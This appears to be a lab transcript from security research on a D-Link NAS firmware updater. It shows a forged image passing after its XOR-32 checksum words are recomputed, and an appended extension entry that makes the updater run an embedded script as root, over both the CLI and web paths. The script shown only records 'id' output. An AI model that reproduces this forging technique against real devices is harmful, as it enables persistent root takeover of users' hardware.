@@ -1,0 +1,317 @@
+=== BEGIN guest_cli ===
+# Linux dlink-000001 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l GNU/Linux
+#  | upload_firmware v1.02.20130409
+installed lab stand-ins:
+-rwxr-xr-x    1 root     root           332 Dec 28 16:54 /sbin/flash_eraseall
+-rwxr-xr-x    1 root     root           928 Dec 28 16:54 /sbin/nanddump
+-rwxr-xr-x    1 root     root           550 Dec 28 16:54 /sbin/nandwrite
+vendor tools left untouched:
+-rwxr-xr-x    1 root     root         14100 Jan 11  2017 /usr/bin/flash_eraseall
+-rwxr-xr-x    1 root     root          9820 Jan 11  2017 /usr/bin/nanddump
+-rwxr-xr-x    1 root     root         14524 Jan 11  2017 /usr/bin/nandwrite
+MTD devices on this board: ls: /dev/mtd*: No such file or directory
+--- vendor reboot calls suppressed by the lab (mydlink agent watchdog):
+### images_md5
+$ md5sum orig.img broken.img forged.img ext.img
+--- exit code: 0
+2015685ea162fb94ad719a85b3f94311  orig.img
+4888281c0855abf19194881bc9ea72ee  broken.img
+346e987bfdcd3da240b6284dba5d96a7  forged.img
+2008730545d047ea976e88aff0a6a9ff  ext.img
+
+--- kernel uImage name field (image bytes 0xA0..0xBF) of each image:
+orig.img : 'Linux-2.6.31.8'
+broken.img : 'GLM-POC unsigned firmware'
+forged.img : 'GLM-POC unsigned firmware'
+ext.img : 'GLM-POC unsigned firmware'
+
+## A. original vendor image (baseline)
+### A_alloc
+$ upload_firmware -c auto
+--- exit code: 0
+sh: can't create /proc/sys/dev/raid/speed_limit_max: nonexistent directory
+killall: mmfm: no process killed
+killall: mmfc: no process killed
+Killed
+sh: you need to specify whom to kill
+killall: rsync: no process killed
+killall: sshd: no process killed
+rm: can't remove '/tmp/provision.conf': No such file or directory
+
+### A_cp
+$ cp /tmp/fw/orig.img /usr/local/upload/firmware
+--- exit code: 0
+
+### A_run
+$ upload_firmware -D -n firmware
+--- exit code: 0
+[upload_firmware.c:784] one percentage bar => 0
+[upload_firmware.c:116] open file /usr/local/upload/firmware
+[upload_firmware.c:1762] Compare magic num status = 1
+[upload_firmware.c:473] CH off 1 = 128
+[upload_firmware.c:474] CH len 1 = 2630616
+[upload_firmware.c:475] CH off 2 = 2630744
+[upload_firmware.c:476] CH len 2 = 1750440
+[upload_firmware.c:477] CH off 3 = 4381184
+[upload_firmware.c:478] CH len 3 = 40695808
+[upload_firmware.c:479] CH off 4 = 45076992
+[upload_firmware.c:480] CH len 4 = 9600
+[upload_firmware.c:481] CH checksum 1 = 38E0C398
+[upload_firmware.c:482] CH checksum 2 = 8CC78DE0
+[upload_firmware.c:483] CH checksum 3 = 26CF000
+[upload_firmware.c:484] CH checksum 4 = 12BCD038
+[upload_firmware.c:485] Next_offset = 0
+[upload_firmware.c:493] calculate checksum_1 = 38E0C398
+[upload_firmware.c:494] calculate checksum_2 = 8CC78DE0
+[upload_firmware.c:495] calculate checksum_3 = 26CF000
+[upload_firmware.c:496] calculate checksum_4 = 12BCD038
+[upload_firmware.c:267] OK: id the the same
+[upload_firmware.c:524] write kernel ok!
+[upload_firmware.c:541] write ramdisk ok!
+[upload_firmware.c:557] write image.cfs ok!
+[upload_firmware.c:573] write default.tar.gz ok!
+[upload_firmware.c:444] Have No Extension File
+[upload_firmware.c:588] upload moudle ok!
+[upload_firmware.c:1862] verify firmware start status = 3
+[upload_firmware.c:1440] -->1 totalRead 2621440 pHeader->len_1 2630616 remainder read size 9176 
+[upload_firmware.c:784] one percentage bar => 91
+[upload_firmware.c:1440] -->1 totalRead 1703936 pHeader->len_1 1750440 remainder read size 46504 
+[upload_firmware.c:784] one percentage bar => 93
+[upload_firmware.c:1440] -->1 totalRead 40632320 pHeader->len_1 40695808 remainder read size 63488 
+[upload_firmware.c:784] one percentage bar => 99
+[upload_firmware.c:1881] verify firmware finish status = 3
+mount: unknown filesystem type 'jffs2'
+umount: /mnt/mydlink: not mounted
+[upload_firmware.c:784] one percentage bar => 100
+[upload_firmware.c:2240] update firmware success
+magic num: 55 aa 33 32 30 52 65 73 63 75 72 65 
+magic num: 44 4e 53 33 32 30 4c 00 55 aa 00 08 
+
+16:55:11 flash_eraseall /dev/mtd1 -> erased /lab/nand/mtd1
+16:55:11 flash_eraseall /dev/mtd2 -> erased /lab/nand/mtd2
+16:55:11 flash_eraseall /dev/mtd3 -> erased /lab/nand/mtd3
+16:55:11 nandwrite /dev/mtd1 /usr/local/upload/uImage : 2630616 bytes md5=949e5dcc93cba1023d7b2d9819ce1523 uImage-name='Linux-2.6.31.8'
+16:55:12 nandwrite /dev/mtd2 /usr/local/upload/uRamdisk : 1750440 bytes md5=355bd5c0baa3a14d9d81f062c0e1c4b3 uImage-name='Ramdisk'
+16:55:14 nandwrite /dev/mtd3 /usr/local/upload/image.cfs : 40695808 bytes md5=e781d67ad38b1fe189aa30979cf348bb uImage-name=''
+(+ 346 nanddump read-back calls, e.g. 16:55:18 nanddump /dev/mtd1 -s 0 -l 131072 -> /usr/local/upload/aaa : rc=0 size=131072)
+
+## B. one field edited, ORIGINAL checksum words kept (negative control)
+### B_cp
+$ cp /tmp/fw/broken.img /usr/local/upload/firmware
+--- exit code: 0
+
+### B_run
+$ upload_firmware -D -n firmware
+--- exit code: 0
+[upload_firmware.c:784] one percentage bar => 0
+[upload_firmware.c:116] open file /usr/local/upload/firmware
+[upload_firmware.c:1762] Compare magic num status = 1
+[upload_firmware.c:473] CH off 1 = 128
+[upload_firmware.c:474] CH len 1 = 2630616
+[upload_firmware.c:475] CH off 2 = 2630744
+[upload_firmware.c:476] CH len 2 = 1750440
+[upload_firmware.c:477] CH off 3 = 4381184
+[upload_firmware.c:478] CH len 3 = 40695808
+[upload_firmware.c:479] CH off 4 = 45076992
+[upload_firmware.c:480] CH len 4 = 9600
+[upload_firmware.c:481] CH checksum 1 = 38E0C398
+[upload_firmware.c:482] CH checksum 2 = 8CC78DE0
+[upload_firmware.c:483] CH checksum 3 = 26CF000
+[upload_firmware.c:484] CH checksum 4 = 12BCD038
+[upload_firmware.c:485] Next_offset = 0
+[upload_firmware.c:493] calculate checksum_1 = 2AE8A73
+[upload_firmware.c:494] calculate checksum_2 = 8CC78DE0
+[upload_firmware.c:495] calculate checksum_3 = 26CF000
+[upload_firmware.c:496] calculate checksum_4 = 12BCD038
+[upload_firmware.c:498] error1
+[upload_firmware.c:602] Checksum error!
+[upload_firmware.c:784] one percentage bar => -4
+[upload_firmware.c:2240] update firmware success
+magic num: 55 aa 33 32 30 52 65 73 63 75 72 65 
+magic num: 44 4e 53 33 32 30 4c 00 55 aa 00 08 
+
+--- files left in /usr/local/upload:
+(+ 0 nanddump read-back calls, e.g. )
+
+## C. forged image (payload edited, magic kept, four XOR-32 words recomputed)
+### C_cp
+$ cp /tmp/fw/forged.img /usr/local/upload/firmware
+--- exit code: 0
+
+### C_run
+$ upload_firmware -D -n firmware
+--- exit code: 0
+[upload_firmware.c:784] one percentage bar => 0
+[upload_firmware.c:116] open file /usr/local/upload/firmware
+[upload_firmware.c:1762] Compare magic num status = 1
+[upload_firmware.c:473] CH off 1 = 128
+[upload_firmware.c:474] CH len 1 = 2630616
+[upload_firmware.c:475] CH off 2 = 2630744
+[upload_firmware.c:476] CH len 2 = 1750440
+[upload_firmware.c:477] CH off 3 = 4381184
+[upload_firmware.c:478] CH len 3 = 40695808
+[upload_firmware.c:479] CH off 4 = 45076992
+[upload_firmware.c:480] CH len 4 = 9600
+[upload_firmware.c:481] CH checksum 1 = 2AE8A73
+[upload_firmware.c:482] CH checksum 2 = 8CC78DE0
+[upload_firmware.c:483] CH checksum 3 = 26CF000
+[upload_firmware.c:484] CH checksum 4 = 12BCD038
+[upload_firmware.c:485] Next_offset = 0
+[upload_firmware.c:493] calculate checksum_1 = 2AE8A73
+[upload_firmware.c:494] calculate checksum_2 = 8CC78DE0
+[upload_firmware.c:495] calculate checksum_3 = 26CF000
+[upload_firmware.c:496] calculate checksum_4 = 12BCD038
+[upload_firmware.c:267] OK: id the the same
+[upload_firmware.c:524] write kernel ok!
+[upload_firmware.c:541] write ramdisk ok!
+[upload_firmware.c:557] write image.cfs ok!
+[upload_firmware.c:573] write default.tar.gz ok!
+[upload_firmware.c:444] Have No Extension File
+[upload_firmware.c:588] upload moudle ok!
+[upload_firmware.c:1862] verify firmware start status = 3
+[upload_firmware.c:1440] -->1 totalRead 2621440 pHeader->len_1 2630616 remainder read size 9176 
+[upload_firmware.c:784] one percentage bar => 91
+[upload_firmware.c:1440] -->1 totalRead 1703936 pHeader->len_1 1750440 remainder read size 46504 
+[upload_firmware.c:784] one percentage bar => 93
+[upload_firmware.c:1440] -->1 totalRead 40632320 pHeader->len_1 40695808 remainder read size 63488 
+[upload_firmware.c:784] one percentage bar => 99
+[upload_firmware.c:1881] verify firmware finish status = 3
+mount: unknown filesystem type 'jffs2'
+umount: /mnt/mydlink: not mounted
+[upload_firmware.c:784] one percentage bar => 100
+[upload_firmware.c:2240] update firmware success
+magic num: 55 aa 33 32 30 52 65 73 63 75 72 65 
+magic num: 44 4e 53 33 32 30 4c 00 55 aa 00 08 
+
+16:56:25 flash_eraseall /dev/mtd1 -> erased /lab/nand/mtd1
+16:56:25 flash_eraseall /dev/mtd2 -> erased /lab/nand/mtd2
+16:56:25 flash_eraseall /dev/mtd3 -> erased /lab/nand/mtd3
+16:56:25 nandwrite /dev/mtd1 /usr/local/upload/uImage : 2630616 bytes md5=7d7a9bc5ad7f1a347b2f929f6daf56cb uImage-name='GLM-POC unsigned firmware'
+16:56:25 nandwrite /dev/mtd2 /usr/local/upload/uRamdisk : 1750440 bytes md5=355bd5c0baa3a14d9d81f062c0e1c4b3 uImage-name='Ramdisk'
+16:56:27 nandwrite /dev/mtd3 /usr/local/upload/image.cfs : 40695808 bytes md5=e781d67ad38b1fe189aa30979cf348bb uImage-name=''
+(+ 346 nanddump read-back calls, e.g. 16:56:34 nanddump /dev/mtd1 -s 0 -l 131072 -> /usr/local/upload/aaa : rc=0 size=131072)
+--- what the stand-in NAND now holds:
+-rw-r--r--    1 root     root       2630616 Dec 28 16:56 /lab/nand/mtd1
+-rw-r--r--    1 root     root       1750440 Dec 28 16:56 /lab/nand/mtd2
+-rw-r--r--    1 root     root      40695808 Dec 28 16:56 /lab/nand/mtd3
+### C_mtd_md5
+$ md5sum /lab/nand/mtd1 /lab/nand/mtd2 /lab/nand/mtd3
+--- exit code: 0
+7d7a9bc5ad7f1a347b2f929f6daf56cb  /lab/nand/mtd1
+355bd5c0baa3a14d9d81f062c0e1c4b3  /lab/nand/mtd2
+e781d67ad38b1fe189aa30979cf348bb  /lab/nand/mtd3
+
+--- kernel uImage name now inside the staged NAND partition mtd1: 'GLM-POC unsigned firmware'
+
+## D. forged image + extension entry (/tmp/poc.sh, chmod 755, execute=1) appended after section 4
+--- ext.img: 45086896 bytes = original image 45086592 bytes + 96-byte entry + 208 byte script
+### D_cp
+$ cp /tmp/fw/ext.img /usr/local/upload/firmware
+--- exit code: 0
+
+### D_run
+$ upload_firmware -D -n firmware
+--- exit code: 0
+[upload_firmware.c:784] one percentage bar => 0
+[upload_firmware.c:116] open file /usr/local/upload/firmware
+[upload_firmware.c:1762] Compare magic num status = 1
+[upload_firmware.c:473] CH off 1 = 128
+[upload_firmware.c:474] CH len 1 = 2630616
+[upload_firmware.c:475] CH off 2 = 2630744
+[upload_firmware.c:476] CH len 2 = 1750440
+[upload_firmware.c:477] CH off 3 = 4381184
+[upload_firmware.c:478] CH len 3 = 40695808
+[upload_firmware.c:479] CH off 4 = 45076992
+[upload_firmware.c:480] CH len 4 = 9600
+[upload_firmware.c:481] CH checksum 1 = 2AE8A73
+[upload_firmware.c:482] CH checksum 2 = 8CC78DE0
+[upload_firmware.c:483] CH checksum 3 = 26CF000
+[upload_firmware.c:484] CH checksum 4 = 12BCD038
+[upload_firmware.c:485] Next_offset = 2AFF780
+[upload_firmware.c:493] calculate checksum_1 = 2AE8A73
+[upload_firmware.c:494] calculate checksum_2 = 8CC78DE0
+[upload_firmware.c:495] calculate checksum_3 = 26CF000
+[upload_firmware.c:496] calculate checksum_4 = 12BCD038
+[upload_firmware.c:267] OK: id the the same
+[upload_firmware.c:524] write kernel ok!
+[upload_firmware.c:541] write ramdisk ok!
+[upload_firmware.c:557] write image.cfs ok!
+[upload_firmware.c:573] write default.tar.gz ok!
+[upload_firmware.c:350] ==========================================================
+[upload_firmware.c:351] Directory: /tmp
+[upload_firmware.c:352] File Name: poc.sh
+[upload_firmware.c:353] EX chmod   = 755
+[upload_firmware.c:354] EX execute   = 1
+[upload_firmware.c:355] EX offset   = 0x02aff7e0
+[upload_firmware.c:356] EX len      = 208
+[upload_firmware.c:357] EX checksum = 0x57717a04
+[upload_firmware.c:358] Next_offset = 0x00000000
+[upload_firmware.c:362] checksum = 57717A04
+[upload_firmware.c:386] Have Internal Disk
+[upload_firmware.c:400] /tmp exist
+[upload_firmware.c:410] create /tmp/poc.sh
+[upload_firmware.c:418] chmod 755 /tmp/poc.sh
+[upload_firmware.c:426] execute /tmp/poc.sh
+[upload_firmware.c:588] upload moudle ok!
+[upload_firmware.c:1862] verify firmware start status = 3
+[upload_firmware.c:1440] -->1 totalRead 2621440 pHeader->len_1 2630616 remainder read size 9176 
+[upload_firmware.c:784] one percentage bar => 91
+[upload_firmware.c:1440] -->1 totalRead 1703936 pHeader->len_1 1750440 remainder read size 46504 
+[upload_firmware.c:784] one percentage bar => 93
+[upload_firmware.c:1440] -->1 totalRead 40632320 pHeader->len_1 40695808 remainder read size 63488 
+[upload_firmware.c:784] one percentage bar => 99
+[upload_firmware.c:1881] verify firmware finish status = 3
+mount: unknown filesystem type 'jffs2'
+umount: /mnt/mydlink: not mounted
+[upload_firmware.c:784] one percentage bar => 100
+[upload_firmware.c:2240] update firmware success
+magic num: 55 aa 33 32 30 52 65 73 63 75 72 65 
+magic num: 44 4e 53 33 32 30 4c 00 55 aa 00 08 
+
+16:57:37 flash_eraseall /dev/mtd1 -> erased /lab/nand/mtd1
+16:57:37 flash_eraseall /dev/mtd2 -> erased /lab/nand/mtd2
+16:57:37 flash_eraseall /dev/mtd3 -> erased /lab/nand/mtd3
+16:57:37 nandwrite /dev/mtd1 /usr/local/upload/uImage : 2630616 bytes md5=7d7a9bc5ad7f1a347b2f929f6daf56cb uImage-name='GLM-POC unsigned firmware'
+16:57:38 nandwrite /dev/mtd2 /usr/local/upload/uRamdisk : 1750440 bytes md5=355bd5c0baa3a14d9d81f062c0e1c4b3 uImage-name='Ramdisk'
+16:57:40 nandwrite /dev/mtd3 /usr/local/upload/image.cfs : 40695808 bytes md5=e781d67ad38b1fe189aa30979cf348bb uImage-name=''
+(+ 346 nanddump read-back calls, e.g. 16:57:44 nanddump /dev/mtd1 -s 0 -l 131072 -> /usr/local/upload/aaa : rc=0 size=131072)
+### D_ls
+$ ls -l /tmp/poc.sh
+--- exit code: 0
+-rwxr-xr-x    1 root     root           208 Dec 28 16:57 /tmp/poc.sh
+
+--- content of the script as created by the vendor updater from the image:
+#!/bin/sh
+# This file is carried inside the forged firmware image and started by upload_firmware.
+id > /tmp/poc_proof.txt 2>&1
+echo "started by: upload_firmware (uid $(id -u)) as $0" >> /tmp/poc_proof.txt
+   --- proof file written by that script when the updater started it:
+uid=0(root) gid=0(root)
+started by: upload_firmware (uid 0) as /tmp/poc.sh
+=== END guest_cli ===
+=== BEGIN guest_web ===
+# updater started by the CGI: still running after 0s: '' (empty = finished)
+--- /usr/local/upload after the web upload (updater removes the staged files itself):
+--- upload_firmware -t (vendor status query):
+--- exit code: 0
+free = 0M
+upload firmware value = 100
+upload firmware verify success
+--- flash calls made by the CGI-spawned updater:
+16:58:56 flash_eraseall /dev/mtd1 -> erased /lab/nand/mtd1
+16:58:56 flash_eraseall /dev/mtd2 -> erased /lab/nand/mtd2
+16:58:56 flash_eraseall /dev/mtd3 -> erased /lab/nand/mtd3
+16:58:56 nandwrite /dev/mtd1 /usr/local/upload/uImage : 2630616 bytes md5=7d7a9bc5ad7f1a347b2f929f6daf56cb uImage-name='GLM-POC unsigned firmware'
+16:58:57 nandwrite /dev/mtd2 /usr/local/upload/uRamdisk : 1750440 bytes md5=355bd5c0baa3a14d9d81f062c0e1c4b3 uImage-name='Ramdisk'
+16:58:59 nandwrite /dev/mtd3 /usr/local/upload/image.cfs : 40695808 bytes md5=e781d67ad38b1fe189aa30979cf348bb uImage-name=''
+(+ 346 nanddump read-back calls: 16:59:03 nanddump /dev/mtd1 -s 0 -l 131072 -> /usr/local/upload/aaa : rc=0 size=131072, ..., 17:00:02 nanddump /dev/mtd3 -s 40632320 -l 63488 -> /usr/local/upload/aaa : rc=0 size=63488)
+--- what the stand-in NAND now holds:
+-rw-r--r--    1 root     root       2630616 Dec 28 16:58 /lab/nand/mtd1
+-rw-r--r--    1 root     root       1750440 Dec 28 16:58 /lab/nand/mtd2
+-rw-r--r--    1 root     root      40695808 Dec 28 16:58 /lab/nand/mtd3
+7d7a9bc5ad7f1a347b2f929f6daf56cb  /lab/nand/mtd1
+355bd5c0baa3a14d9d81f062c0e1c4b3  /lab/nand/mtd2
+e781d67ad38b1fe189aa30979cf348bb  /lab/nand/mtd3
+--- kernel uImage name now inside the staged NAND partition mtd1: 'GLM-POC unsigned firmware'
+--- vendor reboot calls answered by the lab shim during this session (mydlink agent watchdog):
+=== END guest_web ===
